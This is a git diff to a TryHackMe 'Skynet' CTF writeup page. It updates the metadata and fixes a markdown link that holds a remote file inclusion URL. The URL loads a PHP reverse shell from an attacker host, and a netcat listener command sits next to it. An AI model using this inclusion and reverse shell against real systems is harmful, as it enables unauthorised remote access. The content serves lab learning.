@@ -1,6 +1,7 @@
 +++
 title = 'Skynet'
 date = '2021-01-01T00:00:00Z'
+lastmod = '2026-03-01T00:10:22+05:30'
 author = 's4ch'
 description = 'Skynet TryHackMe writeup'
 summary = 'Skynet TryHackMe room writeup'
@@ -338,7 +339,7 @@ mysql:x:114:123:MySQL Server,,,:/nonexistent:/bin/false
 </div>
 ```
 
-[http://10.10.154.180/45kra24zxs28v3yd/administrator/alerts/alertConfigField.php?urlConfig=http://10.8.106.222/php-reverse-shell.php](<[/alerts/alertConfigField.php?urlConfig=http://10.8.106.222/php-reverse-shell.php](http://10.10.154.180/45kra24zxs28v3yd/administrator/alerts/alertConfigField.php?urlConfig=http://10.8.106.222/php-reverse-shell.php)>)
+[http://10.10.154.180/45kra24zxs28v3yd/administrator/alerts/alertConfigField.php?urlConfig=http://10.8.106.222/php-reverse-shell.php](http://10.10.154.180/45kra24zxs28v3yd/administrator/alerts/alertConfigField.php?urlConfig=http://10.8.106.222/php-reverse-shell.php)
 
 ```
 kali@kali:~/CTFs/tryhackme/Skynet$ nc -nlvp 9001
